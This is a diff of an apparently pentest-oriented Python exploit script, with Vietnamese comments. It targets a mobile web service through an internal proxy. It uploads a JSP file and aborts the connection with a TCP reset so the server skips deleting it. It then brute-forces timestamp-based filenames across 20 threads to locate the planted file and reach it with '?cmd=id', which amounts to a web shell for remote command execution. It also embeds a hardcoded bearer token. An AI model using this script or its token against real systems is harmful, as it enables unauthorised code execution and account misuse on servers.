@@ -51,11 +51,11 @@ PROXY = ("10.255.249.230", 8888)
 TARGET_HOST = "10.30.132.82"
 TARGET_PORT = 8081
 TOKEN = "eyJhbGciOiJFUzI1NiJ9.eyJzdWIiOiIxODEwOTQiLCJlbXBsb3llZUlkIjo0NzA1NDQsImVtcGxveWVlQ29kZSI6IjE4MTA5NCIsInVzZXJuYW1lIjoiMTgxMDk0IiwiaXN2aXAiOjEsInNzaWQiOiI0ZDc4NGYzNC0xMTE0LTQyNDQtODUxOS02ZGNhYTY5MzlhZWYiLCJkZXZpY2VMb2NhbFNlbmQiOiJNb3ppbGxhLzUuMCAoV2luZG93cyBOVCAxMC4wOyBXaW42NDsgeDY0OyBydjoxNTkuMCkgR2Vja28vMjAxMDAxMDEgRmlyZWZveC8xNTkuMEFORCIsImlhdCI6MTc5ODUxMDI2NiwiZXhwIjoxNzk4NTk2NjY2LCJpc3MiOiJ0dWFuZG41QHZpZXR0ZWwuY29tLnZuIn0.NytXGmoDskOjqYw4Xt_Xl4zl6-sabJxm22UVQ5i7AKy0j_WVdMoY9E2R2eJv9v-nTwhxQOsXLgKFDTGOb0JWHQ"
-FILEPATH = "<NEW_ATTACHMENT_PATH>"
+FILEPATH = "470544/1798529606274_4b5962a-e7a0-4978-bc29-45503e1fb482.jsp"
 
 def connect_via_proxy():
     s = socket.socket()
-    s.settimeout(10)
+    s.settimeout(15)
     s.connect(PROXY)
     s.send(f"CONNECT {TARGET_HOST}:{TARGET_PORT} HTTP/1.1\r\nHost: {TARGET_HOST}:{TARGET_PORT}\r\n\r\n".encode())
     resp = s.recv(4096)
@@ -64,7 +64,7 @@ def connect_via_proxy():
     return s
 
 def recv_all(s):
-    s.settimeout(10)
+    s.settimeout(15)
     data = b""
     while True:
         try:
@@ -91,56 +91,92 @@ def make_request(filename):
     return req.encode()
 
 results = {}
-barrier = threading.Barrier(3)
+found = threading.Event()
 
-def send_probe(name, order):
-    s = connect_via_proxy()
-    req = make_request("/vcspentest.jsp")
-    barrier.wait()
-    if order == 3:
-        time.sleep(0.002)
-    s.send(req)
-    resp = recv_all(s)
-    s.close()
-    results[name] = resp
+# ============ PHASE 1: Lay 1 timestamp lam moc ============
+print("[Phase 1] Lay timestamp moc...")
 
-def send_real(name):
+s = connect_via_proxy()
+s.send(make_request("/vcspentest.jsp"))
+resp = recv_all(s)
+s.close()
+
+timestamps = re.findall(r'ServiceMobile_V02/(\d{13})', resp)
+if not timestamps:
+    print("[!] Khong tim thay timestamp!")
+    print(resp[-400:])
+    exit(1)
+
+t_mid = int(timestamps[0])
+t_min = t_mid - 500
+t_max = t_mid + 500
+print(f"[*] Timestamp moc: {t_mid}")
+print(f"[*] Range: {t_min}..{t_max} (1001 values)")
+
+# ============ PHASE 2: Real + Brute +-500 CUNG LUC ============
+print(f"\n[Phase 2] Real (RST) + brute 1001 GETs...")
+
+def send_real():
     s = connect_via_proxy()
     req = make_request("vcspentest.jsp")
-    barrier.wait()
-    time.sleep(0.001)
     s.send(req)
-    # SO_LINGER timeout=0 → close() gui RST thay vi FIN
+    time.sleep(0.5)
     s.setsockopt(socket.SOL_SOCKET, socket.SO_LINGER, struct.pack('ii', 1, 0))
-    s.close()  # RST! server nhan Connection reset → IOException → skip delete
-    results[name] = "RST sent (not FIN)"
+    s.close()
+    print("[*] Real: sent + RST")
 
-t1 = threading.Thread(target=send_probe, args=("before", 1))
-t2 = threading.Thread(target=send_real,  args=("real",))
-t3 = threading.Thread(target=send_probe, args=("after", 3))
+def brute_batch(t_start, t_end):
+    """Moi thread quet 1 batch lien tuc"""
+    for t_val in range(t_start, t_end):
+        if found.is_set():
+            return
+        try:
+            s = connect_via_proxy()
+            get_req = (
+                f"GET /ServiceMobile_V02/{t_val}vcspentest.jsp HTTP/1.1\r\n"
+                f"Host: {TARGET_HOST}:{TARGET_PORT}\r\n"
+                f"Connection: close\r\n"
+                f"\r\n"
+            ).encode()
+            s.send(get_req)
+            s.settimeout(5)
+            resp = s.recv(8192).decode(errors='ignore')
+            s.close()
+            if resp:
+                status_line = resp.split("\r\n")[0]
+                if "404" not in status_line and "400" not in status_line:
+                    found.set()
+                    results["HIT"] = (t_val, status_line, resp[:800])
+                    print(f"\n[!!!] HIT! T={t_val} | {status_line}")
+                    return
+        except:
+            pass
 
-t1.start(); t2.start(); t3.start()
-t1.join();  t2.join();  t3.join()
+# Real request
+rt = threading.Thread(target=send_real)
+rt.start()
 
-print("=== Before ===")
-print(results["before"][-600:])
-print("\n=== Real ===")
-print(results["real"])
-print("\n=== After ===")
-print(results["after"][-600:])
+# Brute force: 20 threads, moi thread ~50 values
+NUM_THREADS = 20
+batch_size = (t_max - t_min + 1) // NUM_THREADS + 1
+brute_threads = []
+for i in range(NUM_THREADS):
+    bs = t_min + i * batch_size
+    be = min(bs + batch_size, t_max + 1)
+    bt = threading.Thread(target=brute_batch, args=(bs, be))
+    brute_threads.append(bt)
+    bt.start()
 
-all_resp = results.get("before","") + results.get("after","")
-timestamps = re.findall(r'ServiceMobile_V02/(\d{13})', all_resp)
-if timestamps:
-    ts = [int(t) for t in timestamps]
-    t_min, t_max = min(ts), max(ts)
-    print(f"\n{'='*50}")
-    print(f"[*] T_before = {ts[0]}")
-    print(f"[*] T_after  = {ts[-1] if len(ts)>1 else '?'}")
-    print(f"[*] Range: {t_max - t_min} ms")
-    print(f"[*] Brute: GET /ServiceMobile_V02/{{T}}vcspentest.jsp?cmd=id")
-    print(f"    T = {t_min}..{t_max}")
+rt.join(timeout=30)
+for bt in brute_threads:
+    bt.join(timeout=30)
+
+# ============ KET QUA ============
+print(f"\n{'='*50}")
+if "HIT" in results:
+    t_val, status, resp = results["HIT"]
+    print(f"[*] THANH CONG!")
+    print(f"[*] URL: http://{TARGET_HOST}:{TARGET_PORT}/ServiceMobile_V02/{t_val}vcspentest.jsp?cmd=id")
+    print(f"\n{resp}")
 else:
-    print("\n[!] Khong tim thay timestamp!")
-    for name in ["before", "after"]:
-        print(f"  [{name}] last 300: {results.get(name,'')[-300:]}")
+    print("[!] Khong hit. Chay lai vai lan.")
